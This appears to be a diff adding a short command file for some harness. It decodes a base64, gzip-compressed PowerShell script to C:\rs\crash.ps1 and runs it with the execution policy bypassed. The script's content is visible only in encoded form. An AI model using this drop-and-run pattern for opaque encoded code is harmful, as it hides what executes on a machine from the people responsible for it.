@@ -1,0 +1,10 @@
+bez-zrzutu
+limit 900
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\crash.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICBwON2sCA2NyYXNoLnBzMQClVG1P2zAQ/t5fcUPRkggS2tIhaBVpEy0TEiuVqNikZR+M4zReHTuznVL68t93bktBE0OT9qlX391zd889l7yW1HIloT8KPBEuwcuT71c38YjY4ke3+5nZMSurSy7YkJQsCHvgidVNbSP3hMEQDSRVGZcTIIZyjn6VeAJWkHEzrYi2MZuzTcat1RjWA11iXg94HnjXn27Hg29X44ub/iBcemoN6wbN4KKbatN4736/cpmpB5N+4VQro3IbDwfj9FJjMw9KT0876awTN+OT5knrPKWGumpwLJVQEwXHlSA2V7rszk87cKxq273QxBSboK1FTQMDGKFF4JXAJfiSU//IV8YSKzlaE11XpPVktNGYkkX2uPdApRdMcmaeX3JRm8IPlw0AryyPvHmC2JGpBLfgg4/PyEG/m9J4VmRHaHBnIJWfoInO/gg+Bj7FriyDmeMRcmQ7ecqAksx5WZfJWRPsY8WSnM9ZhuUNE4za11LQSazFKbdO/LuDdxviGwFUmpdEu7kcY8RCbhJpcwO/ak5dBjGGTyQIZi3TyZ0fYqu5qS0XUBsJW8CfqtaSCCiTTuu8c9LsAEk+tDvtszO466IqnBCGtRCOGpkEqK9otG8h6ms+Y9ebAnAXxn1sdViX90xjuNPLHAUap887RHYdbJrG6ah4NJwSsYHw5J5e2NPrzWENTBgG/wGy3u/nTbIz9oLs8O0c/vqCdrHPC2r9bQdKBx5Pmj2PQyQstJsQEZnBu2DMjKPXFjhfGqL/8DBcGsFYBVGJcU03zUsqTKXJQ7ZwdBw47R6gP6DFNMN2N+u73TS1O2VApdRYSCoUj7oXrDQrprXSZkWVxlOwK7wLWKAe2AInUKunMB+hdvPhh0QbbHqnjS1yGI9RjcE/EvcH2evGG9f1Gx/R8qrwBAAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\crash.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\crash.ps1').Length
+XX
+ps <<XX
+cd C:\rs
+pwsh -NoProfile -ExecutionPolicy Bypass -File C:\rs\crash.ps1 2>&1 | Out-String -Width 300
+XX
